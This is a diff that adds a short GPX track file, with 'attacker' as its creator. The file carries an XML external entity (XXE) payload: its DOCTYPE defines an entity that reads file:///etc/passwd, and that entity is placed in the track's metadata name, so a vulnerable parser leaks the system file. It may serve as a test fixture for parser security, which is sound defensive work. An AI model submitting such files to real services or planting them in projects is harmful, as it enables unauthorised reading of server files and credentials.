@@ -1,0 +1,11 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE gpx [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<gpx version="1.1" creator="attacker" xmlns="http://www.topografix.com/GPX/1/1">
+  <metadata><name>&xxe;</name></metadata>
+  <trk><trkseg>
+    <trkpt lat="39.6" lon="2.9"/>
+    <trkpt lat="39.7" lon="2.9"/>
+  </trkseg></trk>
+</gpx>
